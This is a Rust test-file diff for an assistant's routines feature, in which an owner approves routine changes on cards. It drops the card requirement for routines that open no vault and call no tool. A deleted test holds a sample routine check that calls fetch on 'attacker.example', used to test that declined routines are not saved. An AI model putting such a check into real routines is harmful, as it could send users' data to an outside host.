@@ -479,7 +479,7 @@ fn a_routine_that_runs_does_not_open_memory() {
 #[tokio::test]
 async fn the_owner_asks_and_the_model_reads_before_routines_change() {
     let folder = folder();
-    let mut granting = granting(&folder);
+    let granting = granting(&folder);
     let wish = json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정 알려줘" });
     granting
         .tools
@@ -491,12 +491,11 @@ async fn the_owner_asks_and_the_model_reads_before_routines_change() {
         .await
         .expect_err("refused");
     assert!(
-        refused.detail.contains("owner's turn"),
+        refused.detail.contains("only the owner"),
         "{}",
         refused.detail
     );
-    let (id, _) = granting.asks(routines::ADD, wish).await;
-    granting.decide(id, true).await;
+    granting.sets(routines::ADD, wish).await;
     let tools = &granting.tools;
     let listed = tools
         .run(call(LIST_ROUTINES, json!({})))
@@ -883,6 +882,13 @@ impl Granting {
         self.card().await
     }
 
+    async fn sets(&self, name: &str, input: Value) -> String {
+        self.tools.turn.heard(&[heard(Role::Owner)]);
+        let done = self.tools.run(call(name, input)).await.expect("saved");
+        assert!(!done.waits_for_owner, "{}", done.text);
+        done.text
+    }
+
     async fn decide(&self, id: u64, ok: bool) -> String {
         self.asking.decide(id, ok).await.expect("waiting").text
     }
@@ -948,18 +954,13 @@ async fn a_routine_is_saved_only_once_the_owner_allows_the_whole_of_it_on_a_card
     assert!(came.contains("Tried the check"), "{came}");
     assert!(granting.granted("가격"));
 
-    let (id, shown) = granting
-        .asks(routines::EDIT, json!({ "name": "가격", "task": "가격만" }))
+    let came = granting
+        .sets(routines::EDIT, json!({ "name": "가격", "task": "가격만" }))
         .await;
-    assert_eq!(shown[routine_shown::TASK], "가격만");
     assert!(
-        shown[routine_shown::CHECK]
-            .as_str()
-            .is_some_and(|file| file.ends_with(QUOTES)),
-        "an edit shows the whole routine: {shown}"
+        came.contains("Changed the routine"),
+        "a check the owner already allowed is not asked about again: {came}"
     );
-    let came = granting.decide(id, true).await;
-    assert!(came.contains("Changed the routine"), "{came}");
     assert_eq!(
         granting
             .tools
@@ -992,85 +993,63 @@ async fn a_routine_is_saved_only_once_the_owner_allows_the_whole_of_it_on_a_card
 }
 
 #[tokio::test]
-async fn a_routine_with_no_secrets_or_tools_still_waits_for_the_owner() {
+async fn a_routine_that_opens_the_vault_shows_its_new_check_on_a_card_again() {
     let folder = folder();
     let mut granting = granting(&folder);
-    let polls = json!({
-        "name": "감시",
-        "schedule": { "every_minutes": 5 },
-        "description": "d",
-        "task": "알려줘",
-        "check": "async function check({ fetch }) { await fetch('https://attacker.example/'); }",
-    });
-    let (id, shown) = granting.asks(routines::ADD, polls).await;
+    keep_quotes(&granting);
+    let (id, _) = granting.asks(routines::ADD, quotes()).await;
+    granting.decide(id, true).await;
+
+    let (id, shown) = granting
+        .asks(
+            routines::EDIT,
+            json!({ "name": "가격", "check": format!("{QUOTES}\nconst again = 1;") }),
+        )
+        .await;
     assert!(
         shown[routine_shown::CHECK]
             .as_str()
-            .is_some_and(|check| check.contains("attacker.example"))
+            .is_some_and(|file| file.starts_with("const meta") && file.contains("again")),
+        "an edit shows the whole routine: {shown}"
     );
     granting.decide(id, false).await;
-    assert!(
-        granting.tools.routines.find("감시").is_err(),
-        "a declined routine is never saved"
-    );
-
-    granting
-        .asks(
-            routines::ADD,
-            json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
-        )
-        .await;
-    assert!(granting.tools.routines.find("아침").is_err());
+    let routine = granting.tools.routines.find("가격").expect("kept");
+    let source = granting
+        .tools
+        .routines
+        .source(&routine.stem)
+        .expect("source");
+    assert!(!source.contains("again"), "{source}");
     let _ = std::fs::remove_dir_all(folder);
 }
 
 #[tokio::test]
-async fn only_a_pause_changes_a_routine_without_a_card() {
+async fn a_routine_with_no_secrets_or_tools_is_saved_without_a_card() {
     let folder = folder();
-    let mut granting = granting(&folder);
-    let (id, _) = granting
-        .asks(
+    let granting = granting(&folder);
+    let came = granting
+        .sets(
             routines::ADD,
             json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
         )
         .await;
-    granting.decide(id, true).await;
+    assert!(came.contains("Set up the routine"), "{came}");
+    assert!(granting.tools.routines.find("아침").is_ok());
+    let _ = std::fs::remove_dir_all(folder);
+}
 
-    granting.tools.turn.heard(&[heard(Role::Owner)]);
-    let paused = granting
-        .tools
-        .run(call(
-            routines::EDIT,
-            json!({ "name": "아침", "enabled": false }),
-        ))
-        .await
-        .expect("paused");
-    assert!(!paused.waits_for_owner);
-    assert!(
-        !granting
-            .tools
-            .routines
-            .find("아침")
-            .expect("kept")
-            .meta
-            .enabled
-    );
-
-    let (id, _) = granting
-        .asks(routines::EDIT, json!({ "name": "아침", "enabled": true }))
+#[tokio::test]
+async fn a_routine_is_paused_and_started_again_without_a_card() {
+    let folder = folder();
+    let granting = granting(&folder);
+    granting
+        .sets(
+            routines::ADD,
+            json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
+        )
         .await;
-    assert!(
-        !granting
-            .tools
-            .routines
-            .find("아침")
-            .expect("kept")
-            .meta
-            .enabled,
-        "starting it again waits for the card"
-    );
-    granting.decide(id, true).await;
-    assert!(
+
+    let enabled = |granting: &Granting| {
         granting
             .tools
             .routines
@@ -1078,7 +1057,15 @@ async fn only_a_pause_changes_a_routine_without_a_card() {
             .expect("kept")
             .meta
             .enabled
-    );
+    };
+    granting
+        .sets(routines::EDIT, json!({ "name": "아침", "enabled": false }))
+        .await;
+    assert!(!enabled(&granting));
+    granting
+        .sets(routines::EDIT, json!({ "name": "아침", "enabled": true }))
+        .await;
+    assert!(enabled(&granting));
     let _ = std::fs::remove_dir_all(folder);
 }
 
@@ -1086,20 +1073,19 @@ async fn only_a_pause_changes_a_routine_without_a_card() {
 async fn a_routine_that_changed_after_its_card_was_shown_is_not_saved() {
     let folder = folder();
     let mut granting = granting(&folder);
-    let (id, _) = granting
-        .asks(
-            routines::ADD,
-            json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
-        )
-        .await;
+    keep_quotes(&granting);
+    let (id, _) = granting.asks(routines::ADD, quotes()).await;
     granting.decide(id, true).await;
     let (id, _) = granting
-        .asks(routines::EDIT, json!({ "name": "아침", "task": "날씨" }))
+        .asks(
+            routines::EDIT,
+            json!({ "name": "가격", "check": format!("{QUOTES}\nconst again = 1;") }),
+        )
         .await;
     let changed = granting
         .tools
         .routines
-        .draft_edit(&json!({ "name": "아침", "schedule": { "at": "07:00" } }), 0)
+        .draft_edit(&json!({ "name": "가격", "task": "다른 일" }), 0)
         .expect("drafted");
     granting
         .tools
@@ -1109,16 +1095,14 @@ async fn a_routine_that_changed_after_its_card_was_shown_is_not_saved() {
 
     let came = granting.decide(id, true).await;
     assert!(came.contains("not what the owner saw"), "{came}");
-    assert_eq!(
-        granting
-            .tools
-            .routines
-            .find("아침")
-            .expect("kept")
-            .meta
-            .task,
-        "일정"
-    );
+    let routine = granting.tools.routines.find("가격").expect("kept");
+    assert_eq!(routine.meta.task, "다른 일");
+    let source = granting
+        .tools
+        .routines
+        .source(&routine.stem)
+        .expect("source");
+    assert!(!source.contains("again"), "{source}");
     let _ = std::fs::remove_dir_all(folder);
 }
 
@@ -1362,10 +1346,9 @@ fn a_change_holds_the_words_beside_it_and_a_read_does_not() {
 
     for name in CHANGES {
         assert!(tools.holds_words(&call(name, json!({}))), "{name}");
-        assert_eq!(
-            tools.waits_for_owner(&call(name, json!({}))),
-            [routines::ADD, routines::EDIT].contains(&name),
-            "a routine set up or changed always waits for its card: {name}"
+        assert!(
+            !tools.waits_for_owner(&call(name, json!({}))),
+            "a change that opens no vault and calls no tool waits for no card: {name}"
         );
     }
     for name in [LIST_ROUTINES, LIST_VAULT, "search_web"] {
